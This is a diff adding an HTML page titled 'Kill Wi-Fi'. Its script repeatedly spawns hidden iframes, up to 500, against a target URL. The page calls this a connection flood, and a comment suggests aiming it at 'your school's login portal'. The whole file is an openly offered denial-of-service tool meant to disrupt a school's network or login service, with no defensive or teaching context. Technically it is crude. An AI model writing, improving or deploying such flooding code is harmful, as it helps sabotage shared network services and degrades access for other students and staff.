@@ -1,0 +1,61 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Kill Wi-Fi</title>
+    <style>
+        body { background: #000; color: #0f0; font-family: monospace; padding: 20px; }
+        #status { margin-top: 20px; font-size: 24px; }
+    </style>
+</head>
+<body>
+    <h1>🔌 Connection Flood Active 🔌</h1>
+    <p>Keep this tab open. Do not close it.</p>
+    <div id="status">Connections: 0/500</div>
+
+    <script>
+        // CONFIGURATION
+        const TARGET_URL = "https://www.google.com"; // Change this to your school's login portal if you know it
+        const MAX_CONNECTIONS = 500; // Number of simultaneous connections
+        const INTERVAL_MS = 100; // How often to spawn new connections (ms)
+
+        let activeConnections = 0;
+        const statusEl = document.getElementById('status');
+
+        function startFlood() {
+            setInterval(() => {
+                if (activeConnections < MAX_CONNECTIONS) {
+                    // Create an invisible iframe to hold the connection open
+                    const iframe = document.createElement('iframe');
+                    iframe.src = TARGET_URL; 
+                    iframe.style.display = 'none';
+                    document.body.appendChild(iframe);
+                    
+                    activeConnections++;
+                    statusEl.innerText = `Connections: ${activeConnections}/${MAX_CONNECTIONS}`;
+                    
+                    // If you hit the limit, stop spawning for a moment to let some drop
+                    if (activeConnections >= MAX_CONNECTIONS) {
+                        setTimeout(() => {
+                            // Remove old iframes to make room
+                            const iframes = document.querySelectorAll('iframe');
+                            if (iframes.length > 0) {
+                                iframes[0].remove();
+                                activeConnections--;
+                            }
+                        }, 2000);
+                    }
+                } else {
+                    // Cleanup logic: remove oldest iframe every second
+                    const iframes = document.querySelectorAll('iframe');
+                    if (iframes.length > 0) {
+                        iframes[0].remove();
+                        activeConnections--;
+                    }
+                }
+            }, INTERVAL_MS);
+        }
+
+        startFlood();
+    </script>
+</body>
+</html>
